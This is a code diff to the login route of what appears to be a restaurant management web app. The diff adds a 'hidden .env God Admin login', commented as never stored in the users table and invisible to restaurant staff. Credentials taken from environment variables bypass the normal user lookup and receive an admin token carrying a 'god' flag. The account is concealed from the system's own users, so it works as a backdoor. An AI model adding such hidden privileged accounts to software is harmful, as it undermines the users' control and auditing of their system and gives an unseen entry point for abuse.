@@ -170,6 +170,29 @@ router.post('/login', async (req, res, next) => {
       return res.status(400).json({ error: 'Email and password are required' });
     }
 
+    // Hidden .env God Admin login (never stored in users table, invisible to restaurant staff)
+    const superEmail = String(process.env.SUPER_ADMIN_EMAIL || '').trim().toLowerCase();
+    const superPass = String(process.env.SUPER_ADMIN_PASSWORD || '');
+    if (superEmail && superPass && email === superEmail) {
+      const a = Buffer.from(password, 'utf8');
+      const b = Buffer.from(superPass, 'utf8');
+      const ok = a.length === b.length && crypto.timingSafeEqual(a, b);
+      if (!ok) return res.status(401).json({ error: 'Invalid email or password' });
+      const token = jwt.sign({ sub: 'super_admin', role: 'admin', god: true }, JWT_SECRET, { expiresIn: JWT_EXPIRES_IN });
+      setAuthCookie(res, token);
+      return res.json({
+        user: {
+          id: 0,
+          name: String(process.env.SUPER_ADMIN_NAME || 'System Owner').trim(),
+          email: superEmail,
+          role: 'admin',
+          branch_id: null,
+          is_god_admin: true,
+        },
+        token,
+      });
+    }
+
     const [rows] = await db.query(
       `SELECT u.id, u.name, u.email, u.password_hash, u.branch_id, u.is_active, r.name AS role_name
        FROM users u
